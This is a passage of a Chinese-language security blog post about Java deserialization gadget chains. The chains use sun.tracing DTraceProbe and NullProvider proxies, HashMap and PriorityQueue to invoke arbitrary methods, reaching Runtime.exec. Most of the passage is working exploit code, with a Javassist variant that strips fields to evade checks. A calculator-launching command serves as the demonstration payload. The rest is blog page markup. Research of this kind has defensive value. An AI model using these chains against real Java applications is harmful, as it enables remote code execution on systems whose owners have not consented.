<span class="hljs-operator">=</span> ClassPool.getDefault();<br>        <span class="hljs-type">CtClass</span> <span class="hljs-variable">ctClass</span> <span class="hljs-operator">=</span> pool.makeClass(<span class="hljs-string">&quot;calc&quot;</span>);<br>        ctClass.setSuperclass(pool.getCtClass(AbstractTranslet.class.getName()));<br>        ctClass.makeClassInitializer().insertAfter(<span class="hljs-string">&quot;java.lang.Runtime.getRuntime().exec(\&quot;open -a calculator\&quot;);&quot;</span>);<br>        <span class="hljs-type">byte</span>[] <span class="hljs-variable">bytecode</span> <span class="hljs-operator">=</span> ctClass.toBytecode();<br>        <span class="hljs-type">TemplatesImpl</span> <span class="hljs-variable">teml</span> <span class="hljs-operator">=</span> utils.getTeml(bytecode);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">dTraceProbe</span> <span class="hljs-operator">=</span> instaniateUnsafe().allocateInstance(Class.forName(<span class="hljs-string">&quot;sun.tracing.dtrace.DTraceProbe&quot;</span>));<br>        <span class="hljs-type">Method</span> <span class="hljs-variable">method_getOutputProperties</span> <span class="hljs-operator">=</span>  Class.forName(<span class="hljs-string">&quot;com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl&quot;</span>).getDeclaredMethod(<span class="hljs-string">&quot;getOutputProperties&quot;</span>);<br>        setField(<span class="hljs-string">&quot;proxy&quot;</span>, dTraceProbe, teml);<br>        setField(<span class="hljs-string">&quot;implementing_method&quot;</span>, dTraceProbe, method_getOutputProperties);<br><br>        <span class="hljs-type">HashMap</span> <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>        <span class="hljs-type">Method</span> <span class="hljs-variable">method_hashcode</span> <span class="hljs-operator">=</span>  Class.forName(<span class="hljs-string">&quot;java.lang.Object&quot;</span>).getDeclaredMethod(<span class="hljs-string">&quot;hashCode&quot;</span>);<br>        map.put(method_hashcode, dTraceProbe);<br><br><span class="hljs-comment">//sun.tracing.PrintStreamProvider，sun.tracing.NullProvider，sun.tracing.MultiplexProvider 选一个构造</span><br>        <span class="hljs-type">InvocationHandler</span> <span class="hljs-variable">nullProvider</span> <span class="hljs-operator">=</span> (InvocationHandler) instaniateUnsafe().allocateInstance(Class.forName(<span class="hljs-string">&quot;sun.tracing.NullProvider&quot;</span>));<br>        setField(<span class="hljs-string">&quot;active&quot;</span>, nullProvider, <span class="hljs-literal">true</span>);<br>        setField(<span class="hljs-string">&quot;providerType&quot;</span>, nullProvider, Class.forName(<span class="hljs-string">&quot;java.lang.Object&quot;</span>));<br>        setField(<span class="hljs-string">&quot;probes&quot;</span>, nullProvider, map);<br><br>        <span class="hljs-type">Object</span> <span class="hljs-variable">proxy</span> <span class="hljs-operator">=</span> Proxy.newProxyInstance(<br>                nullProvider.getClass().getClassLoader(),<br>                <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>().getClass().getInterfaces(),<br>                nullProvider);<br><br><br><span class="hljs-comment">//        LinkedHashSet set = new LinkedHashSet();</span><br><span class="hljs-comment">//        set.add(proxy);</span><br>        <span class="hljs-type">HashMap</span> <span class="hljs-variable">s</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>        utils.setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>        Class nodeC;<br>        <span class="hljs-keyword">try</span> &#123;<br>            nodeC = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Node&quot;</span>);<br>        &#125; <span class="hljs-keyword">catch</span> (ClassNotFoundException e) &#123;<br>            nodeC = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Entry&quot;</span>);<br>        &#125;<br>        <span class="hljs-type">Constructor</span> <span class="hljs-variable">nodeCons</span> <span class="hljs-operator">=</span> nodeC.getDeclaredConstructor(<span class="hljs-type">int</span>.class, Object.class, Object.class, nodeC);<br>        nodeCons.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeC, <span class="hljs-number">1</span>);<br>        Array.set(tbl, <span class="hljs-number">0</span>, nodeCons.newInstance(<span class="hljs-number">0</span>, proxy, proxy, <span class="hljs-literal">null</span>));<br>        utils.setFieldValue(s, <span class="hljs-string">&quot;table&quot;</span>, tbl);<br></code></pre></td></tr></table></figure>
+
+<p>这样我们就行调用任意类的无参数方法类。</p>
+<h4 id="一个参数（PriorityQueue触发）"><a href="#一个参数（PriorityQueue触发）" class="headerlink" title="一个参数（PriorityQueue触发）"></a>一个参数（PriorityQueue触发）</h4><p>那要是我们想调用一个有参数方法了，满足的入口类，很容易就想到了优先队列的queue的触发compareTo，接口<strong>java.lang.Comparable</strong></p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><code class="hljs java">        <span class="hljs-type">Object</span> <span class="hljs-variable">dTraceProbe</span> <span class="hljs-operator">=</span> utils.createWithoutConstructor(<span class="hljs-string">&quot;sun.tracing.dtrace.DTraceProbe&quot;</span>);<br>        <span class="hljs-type">Method</span> <span class="hljs-variable">exec</span> <span class="hljs-operator">=</span> Runtime.class.getMethod(<span class="hljs-string">&quot;exec&quot;</span>, String.class);<br>        utils.setFieldValue(dTraceProbe,<span class="hljs-string">&quot;proxy&quot;</span>, Runtime.getRuntime());<br>        utils.setFieldValue(dTraceProbe,<span class="hljs-string">&quot;implementing_method&quot;</span>, exec);<br><br>        <span class="hljs-type">HashMap</span> <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>        <span class="hljs-type">Method</span> <span class="hljs-variable">method</span> <span class="hljs-operator">=</span> Comparable.class.getMethod(<span class="hljs-string">&quot;compareTo&quot;</span>, Object.class);<br>        map.put(method, dTraceProbe);<br><br>        <span class="hljs-type">InvocationHandler</span> <span class="hljs-variable">handler</span> <span class="hljs-operator">=</span> (InvocationHandler) utils.createWithoutConstructor(<span class="hljs-string">&quot;sun.tracing.NullProvider&quot;</span>);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">proxy</span> <span class="hljs-operator">=</span> Proxy.newProxyInstance(<br>                handler.getClass().getClassLoader(),<br>                <span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[]&#123;Comparable.class&#125;,<br>                handler);<br><br>        utils.setFieldValue(handler,<span class="hljs-string">&quot;active&quot;</span>, <span class="hljs-literal">true</span>);<br><span class="hljs-comment">//        utils.setFieldValue(handler, &quot;providerType&quot;,Class.forName(&quot;java.lang.Object&quot;));</span><br>        utils.setFieldValue(handler, <span class="hljs-string">&quot;providerType&quot;</span>,Class.forName(Comparable.class.getName()));<br>        utils.setFieldValue(handler, <span class="hljs-string">&quot;probes&quot;</span>, map);<br><br><br>        <span class="hljs-type">PriorityQueue</span> <span class="hljs-variable">queue</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">PriorityQueue</span>(<span class="hljs-number">1</span> );<br><br>        utils.setFieldValue(queue, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">2</span>);<br><br>        <span class="hljs-comment">//exec触发</span><br>        utils.setFieldValue(queue, <span class="hljs-string">&quot;queue&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]&#123;proxy,<span class="hljs-string">&quot;open -a calculator&quot;</span>&#125;); <span class="hljs-comment">//comparator为null,siftDownComparable，触发compareTo进行代理</span><br></code></pre></td></tr></table></figure>
+
+<h4 id="两个参数（PriorityQueue触发）"><a href="#两个参数（PriorityQueue触发）" class="headerlink" title="两个参数（PriorityQueue触发）"></a>两个参数（PriorityQueue触发）</h4><p>一个参数的方法我们不满足，我们想触发两个有参数的方法，还是优先队列的queue的触发compare，<strong>java.util.Comparator</strong></p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">Object</span> <span class="hljs-variable">dTraceProbe</span> <span class="hljs-operator">=</span> utils.createWithoutConstructor(<span class="hljs-string">&quot;sun.tracing.dtrace.DTraceProbe&quot;</span>);<br> <span class="hljs-type">Method</span> <span class="hljs-variable">exec</span> <span class="hljs-operator">=</span> Runtime.class.getMethod(<span class="hljs-string">&quot;exec&quot;</span>, String.class, String[].class);<br> utils.setFieldValue(dTraceProbe,<span class="hljs-string">&quot;proxy&quot;</span>, Runtime.getRuntime());<br> utils.setFieldValue(dTraceProbe,<span class="hljs-string">&quot;implementing_method&quot;</span>, exec);<br><br><br> <span class="hljs-type">HashMap</span> <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br> <span class="hljs-type">Method</span> <span class="hljs-variable">method</span> <span class="hljs-operator">=</span> Comparator.class.getMethod(<span class="hljs-string">&quot;compare&quot;</span>, Object.class, Object.class);<br> map.put(method, dTraceProbe);<br><br> <span class="hljs-type">InvocationHandler</span> <span class="hljs-variable">handler</span> <span class="hljs-operator">=</span> (InvocationHandler) utils.createWithoutConstructor(<span class="hljs-string">&quot;sun.tracing.NullProvider&quot;</span>);<br> <span class="hljs-type">Object</span> <span class="hljs-variable">proxy</span> <span class="hljs-operator">=</span> Proxy.newProxyInstance(<br>         handler.getClass().getClassLoader(),<br>         <span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[]&#123;Comparator.class&#125;,<br>         handler);<br><br> utils.setFieldValue(handler,<span class="hljs-string">&quot;active&quot;</span>, <span class="hljs-literal">true</span>);<br> utils.setFieldValue(handler, <span class="hljs-string">&quot;providerType&quot;</span>,Class.forName(Comparator.class.getName()));<br> utils.setFieldValue(handler, <span class="hljs-string">&quot;probes&quot;</span>, map);<br><br><br> <span class="hljs-type">PriorityQueue</span> <span class="hljs-variable">queue</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">PriorityQueue</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">AttrCompare</span>() );<br><br> utils.setFieldValue(queue, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">2</span>);<br><br><br> <span class="hljs-comment">//exec触发</span><br> utils.setFieldValue(queue, <span class="hljs-string">&quot;queue&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]&#123;<span class="hljs-string">&quot;open -a calculator&quot;</span>,<span class="hljs-literal">null</span>&#125;);<br> utils.setFieldValue(queue, <span class="hljs-string">&quot;comparator&quot;</span>, proxy);  <span class="hljs-comment">//comparator不为null,进去siftUpUsingComparator，触发compare进行代理</span><br></code></pre></td></tr></table></figure>
+
+<p>然后就是各种实现类的替换，来进行绕过了， 虽然也不用， 思路就是这个思路哦</p>
+<h4 id="二次代理替换-没什么用-因为fied也会进行序列化，绕过不过resolver检查"><a href="#二次代理替换-没什么用-因为fied也会进行序列化，绕过不过resolver检查" class="headerlink" title="二次代理替换(没什么用,因为fied也会进行序列化，绕过不过resolver检查 )"></a>二次代理替换(没什么用,因为fied也会进行序列化，绕过不过resolver检查 )</h4><p><strong>CustomCompositeInvocationHandlerImpl</strong> 来替换二次,</p>
+<p>这个类有个stub 属性，不好赋值，直接暴力替换字符即可。</p>
+<p>或者使用javasist删除fied,和对应的方法。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-comment">//删除stub在序列化时带来的干扰</span><br><span class="hljs-keyword">try</span> &#123;<br>        <span class="hljs-type">ClassPool</span> <span class="hljs-variable">pool1</span> <span class="hljs-operator">=</span> ClassPool.getDefault();<br>        <span class="hljs-type">CtClass</span> <span class="hljs-variable">CustomCompositeInvocationHandlerImpl</span> <span class="hljs-operator">=</span> pool1.get(<span class="hljs-string">&quot;com.sun.corba.se.impl.presentation.rmi.InvocationHandlerFactoryImpl$CustomCompositeInvocationHandlerImpl&quot;</span>);<br>        <span class="hljs-type">CtField</span> <span class="hljs-variable">stub</span> <span class="hljs-operator">=</span> CustomCompositeInvocationHandlerImpl.getDeclaredField(<span class="hljs-string">&quot;stub&quot;</span>);<br>        CustomCompositeInvocationHandlerImpl.removeField(stub);<br>        <span class="hljs-keyword">for</span> (CtMethod declaredMethod : CustomCompositeInvocationHandlerImpl.getDeclaredMethods()) &#123;<br>            <span class="hljs-keyword">if</span> (declaredMethod.getName().equals(<span class="hljs-string">&quot;setProxy&quot;</span>)||declaredMethod.getName().equals(<span class="hljs-string">&quot;getProxy&quot;</span>)) &#123;<br>                CustomCompositeInvocationHandlerImpl.removeMethod(declaredMethod);<br>            &#125;<br>        &#125;<br>        <span class="hljs-keyword">for</span> (CtMethod method : CustomCompositeInvocationHandlerImpl.getMethods()) &#123;<br>            <span class="hljs-keyword">if</span> (method.getName().equals(<span class="hljs-string">&quot;CustomCompositeInvocationHandlerImpl&quot;</span>)||method.getName().equals(<span class="hljs-string">&quot;writeReplace&quot;</span>)) &#123;<br>                CustomCompositeInvocationHandlerImpl.removeMethod(method);<br>            &#125;<br>        &#125;<br>        CustomCompositeInvocationHandlerImpl.toClass();<br>    &#125; <span class="hljs-keyword">catch</span> (Exception e) &#123;<br>    &#125;<br><br>    <span class="hljs-type">ClassPool</span> <span class="hljs-variable">pool</span> <span class="hljs-operator">=</span> ClassPool.getDefault();<br>    <span class="hljs-type">CtClass</span> <span class="hljs-variable">ctClass</span> <span class="hljs-operator">=</span> pool.makeClass(<span class="hljs-string">&quot;calc&quot;</span>);<br>    ctClass.setSuperclass(pool.getCtClass(AbstractTranslet.class.getName()));<br>    ctClass.makeClassInitializer().insertAfter(<span class="hljs-string">&quot;java.lang.Runtime.getRuntime().exec(\&quot;open -a calculator\&quot;);&quot;</span>);<br>    <span class="hljs-type">byte</span>[] <span class="hljs-variable">bytecode</span> <span class="hljs-operator">=</span> ctClass.toBytecode();<br>    <span class="hljs-type">TemplatesImpl</span> <span class="hljs-variable">teml</span> <span class="hljs-operator">=</span> utils.getTeml(bytecode);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">dTraceProbe</span> <span class="hljs-operator">=</span> instaniateUnsafe().allocateInstance(Class.forName(<span class="hljs-string">&quot;sun.tracing.dtrace.DTraceProbe&quot;</span>));<br>    <span class="hljs-type">Method</span> <span class="hljs-variable">method_getOutputProperties</span> <span class="hljs-operator">=</span>  Class.forName(<span class="hljs-string">&quot;com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl&quot;</span>).getDeclaredMethod(<span class="hljs-string">&quot;getOutputProperties&quot;</span>);<br>    setField(<span class="hljs-string">&quot;proxy&quot;</span>, dTraceProbe, teml);<br>    setField(<span class="hljs-string">&quot;implementing_method&quot;</span>, dTraceProbe, method_getOutputProperties);<br><br>    <span class="hljs-type">HashMap</span> <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>    <span class="hljs-type">Method</span> <span class="hljs-variable">method_hashcode</span> <span class="hljs-operator">=</span>  Class.forName(<span class="hljs-string">&quot;java.lang.Object&quot;</span>).getDeclaredMethod(<span class="hljs-string">&quot;hashCode&quot;</span>);<br>    map.put(method_hashcode, dTraceProbe);<br><br>    <span class="hljs-type">Object</span> <span class="hljs-variable">nullProvider</span> <span class="hljs-operator">=</span> instaniateUnsafe().allocateInstance(Class.forName(<span class="hljs-string">&quot;sun.tracing.NullProvider&quot;</span>));<br>    setField(<span class="hljs-string">&quot;active&quot;</span>, nullProvider, <span class="hljs-literal">true</span>);<br>    setField(<span class="hljs-string">&quot;providerType&quot;</span>, nullProvider, Class.forName(<span class="hljs-string">&quot;java.lang.Object&quot;</span>));<br>    setField(<span class="hljs-string">&quot;probes&quot;</span>, nullProvider, map);<br><br><br>    <span class="hljs-type">InvocationHandler</span> <span class="hljs-variable">handler</span> <span class="hljs-operator">=</span> (InvocationHandler) instaniateUnsafe().allocateInstance(Class.forName(<span class="hljs-string">&quot;com.sun.corba.se.impl.presentation.rmi.InvocationHandlerFactoryImpl$CustomCompositeInvocationHandlerImpl&quot;</span>));<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">proxy</span> <span class="hljs-operator">=</span> Proxy.newProxyInstance(<br>            handler.getClass().getClassLoader(),<br>            <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>().getClass().getInterfaces(),<br>            handler);<br><br>    utils.setFieldValue(handler, <span class="hljs-string">&quot;defaultHandler&quot;</span>, nullProvider);<br>    utils.setFieldValue(handler, <span class="hljs-string">&quot;classToInvocationHandler&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">LinkedHashMap</span>());<br><br><br>    <span class="hljs-type">HashMap</span> <span class="hljs-variable">s</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>    utils.setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>    Class nodeC;<br>    <span class="hljs-keyword">try</span> &#123;<br>        nodeC = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Node&quot;</span>);<br>    &#125; <span class="hljs-keyword">catch</span> (ClassNotFoundException e) &#123;<br>        nodeC = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Entry&quot;</span>);<br>    &#125;<br>    <span class="hljs-type">Constructor</span> <span class="hljs-variable">nodeCons</span> <span class="hljs-operator">=</span> nodeC.getDeclaredConstructor(<span class="hljs-type">int</span>.class, Object.class, Object.class, nodeC);<br>    nodeCons.setAccessible(<span class="hljs-literal">true</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeC, <span class="hljs-number">1</span>);<br>    Array.set(tbl, <span class="hljs-number">0</span>, nodeCons.newInstance(<span class="hljs-number">0</span>, proxy, proxy, <span class="hljs-literal">null</span>));<br>    utils.setFieldValue(s, <span class="hljs-string">&quot;table&quot;</span>, tbl);<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x04-总结"><a href="#0x04-总结" class="headerlink" title="0x04 总结"></a>0x04 总结</h3><p>**com.sun.corba.se.spi.orbutil.proxy.CompositeInvocationHandlerImpl **以及子类 一个二次调用动态代理的类，继承Serializable。</p>
+<p>说不定能用上。</p>
+<p>任意类无参数到两个参数 利用链的构造。</p>
+<h3 id="Reference"><a href="#Reference" class="headerlink" title="Reference"></a>Reference</h3><p><a target="_blank" rel="noopener" href="https://xz.aliyun.com/t/10360">https://xz.aliyun.com/t/10360</a></p>
+
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+  
+</div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>java动态代理触发触发命令执行</div>
+      <div>https://unam4.github.io/2024/12/28/java动态代理触发触发命令执行/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>unam4</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2024年12月28日</div>
+        </div>
+      
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                      <a href="/2025/01/02/jdk-tomcat%E4%B8%8Bjspshell%E5%AD%A6%E4%B9%A0/" title="jdk-tomcat下jspshell学习">
+                        <i class="iconfont icon-arrowleft"></i>
+                        <span class="hidden-mobile">jdk-tomcat下jspshell学习</span>
+                        <span class="visible-mobile">上一篇</span>
+                      </a>
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2024/12/26/jndi%E6%96%B0%E6%94%BB%E5%87%BB%E9%9D%A2%E6%8E%A2%E7%B4%A2/" title="jndi新攻击面探索">
+                        <span class="hidden-mobile">jndi新攻击面探索</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+  <script type="text/javascript">
+    Fluid.utils.loadComments('#comments', function() {
+      var light = 'github-light';
+      var dark = 'github-dark';
+      var schema = document.documentElement.getAttribute('data-user-color-scheme');
+      if (schema === 'dark') {
+        schema = dark;
+      } else {
+        schema = light;
+      }
+      window.UtterancesThemeLight = light;
+      window.UtterancesThemeDark = dark;
+      var s = document.createElement('script');
+      s.setAttribute('src', 'https://utteranc.es/client.js');
+      s.setAttribute('repo', 'unam4/unam4-commect');
+      s.setAttribute('issue-term', 'pathname');
+      
+      s.setAttribute('label', 'utterances');
+      
+      s.setAttribute('theme', schema);
+      s.setAttribute('crossorigin', 'anonymous');
+      document.getElementById('comments').appendChild(s);
+    })
+  </script>
+  <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
+      <div class="modal-body mx-3">
+        <div class="md-form mb-5">
+          <input type="text" id="local-search-input" class="form-control validate">
+          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
+        </div>
+        <div class="list-group" id="local-search-result"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+    
+
+    
+  </main>
+
+  <footer>
+    <div class="footer-inner">
+  
+    <div class="footer-content">
+       <a href="https://hexo.io" target="_blank" rel="nofollow noopener"><span>Hexo</span></a> <i class="iconfont icon-love"></i> <a href="https://github.com/fluid-dev/hexo-theme-fluid" target="_blank" rel="nofollow noopener"><span>Fluid</span></a> 
+    </div>
+  
+  
+    <div class="statistics">
+  
+  
+
+  
+    
+      <span id="busuanzi_container_site_pv" style="display: none">
+        总访问量 
+        <span id="busuanzi_value_site_pv"></span>
+         次
+      </span>
+    
+    
+      <span id="busuanzi_container_site_uv" style="display: none">
+        总访客数 
+        <span id="busuanzi_value_site_uv"></span>
+         人
+      </span>
+    
+    
+  
+</div>
+
+  
+  
+  
+</div>
+
+  </footer>
+
+  <!-- Scripts -->
+  
+  <script  src="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.js" ></script>
+  <link  rel="stylesheet" href="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.css" />
+
+  <script>
+    NProgress.configure({"showSpinner":false,"trickleSpeed":100})
+    NProgress.start()
+    window.addEventListener('load', function() {
+      NProgress.done();
+    })
+  </script>
+
+
+<script  src="https://lib.baomitu.com/jquery/3.6.4/jquery.min.js" ></script>
+<script  src="https://lib.baomitu.com/twitter-bootstrap/4.6.1/js/bootstrap.min.js" ></script>
+<script  src="/js/events.js" ></script>
+<script  src="/js/plugins.js" ></script>
+
+
+  <script  src="https://lib.baomitu.com/typed.js/2.0.12/typed.min.js" ></script>
+  <script>
+    (function (window, document) {
+      var typing = Fluid.plugins.typing;
+      var subtitle = document.getElementById('subtitle');
+      if (!subtitle || !typing) {
+        return;
+      }
+      var text = subtitle.getAttribute('data-typed-text');
+      
+        typing(text);
+      
+    })(window, document);
+  </script>
+
+
+
+
+  
+    <script  src="/js/img-lazyload.js" ></script>
+  
+
+
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/tocbot/4.20.1/tocbot.min.js', function() {
+    var toc = jQuery('#toc');
+    if (toc.length === 0 || !window.tocbot) { return; }
+    var boardCtn = jQuery('#board-ctn');
+    var boardTop = boardCtn.offset().top;
+
+    window.tocbot.init(Object.assign({
+      tocSelector     : '#toc-body',
+      contentSelector : '.markdown-body',
+      linkClass       : 'tocbot-link',
+      activeLinkClass : 'tocbot-active-link',
+      listClass       : 'tocbot-list',
+      isCollapsedClass: 'tocbot-is-collapsed',
+      collapsibleClass: 'tocbot-is-collapsible',
+      scrollSmooth    : true,
+      includeTitleTags: true,
+      headingsOffset  : -boardTop,
+    }, CONFIG.toc));
+    if (toc.find('.toc-list-item').length > 0) {
+      toc.css('visibility', 'visible');
+    }
+
+    Fluid.events.registerRefreshCallback(function() {
+      if ('tocbot' in window) {
+        tocbot.refresh();
+        var toc = jQuery('#toc');
+        if (toc.length === 0 || !tocbot) {
+          return;
+        }
+        if (toc.find('.toc-list-item').length > 0) {
+          toc.css('visibility', 'visible');
+        }
+      }
+    });
+  });
+</script>
+
+
+  <script src=https://lib.baomitu.com/clipboard.js/2.0.11/clipboard.min.js></script>
+
+  <script>Fluid.plugins.codeWidget();</script>
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/anchor-js/4.3.1/anchor.min.js', function() {
+    window.anchors.options = {
+      placement: CONFIG.anchorjs.placement,
+      visible  : CONFIG.anchorjs.visible
+    };
+    if (CONFIG.anchorjs.icon) {
+      window.anchors.options.icon = CONFIG.anchorjs.icon;
+    }
+    var el = (CONFIG.anchorjs.element || 'h1,h2,h3,h4,h5,h6').split(',');
+    var res = [];
+    for (var item of el) {
+      res.push('.markdown-body > ' + item.trim());
+    }
+    if (CONFIG.anchorjs.placement === 'left') {
+      window.anchors.options.class = 'anchorjs-link-left';
+    }
+    window.anchors.add(res.join(', '));
+
+    Fluid.events.registerRefreshCallback(function() {
+      if ('anchors' in window) {
+        anchors.removeAll();
+        var el = (CONFIG.anchorjs.element || 'h1,h2,h3,h4,h5,h6').split(',');
+        var res = [];
+        for (var item of el) {
+          res.push('.markdown-body > ' + item.trim());
+        }
+        if (CONFIG.anchorjs.placement === 'left') {
+          anchors.options.class = 'anchorjs-link-left';
+        }
+        anchors.add(res.join(', '));
+      }
+    });
+  });
+</script>
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.js', function() {
+    Fluid.plugins.fancyBox();
+  });
+</script>
+
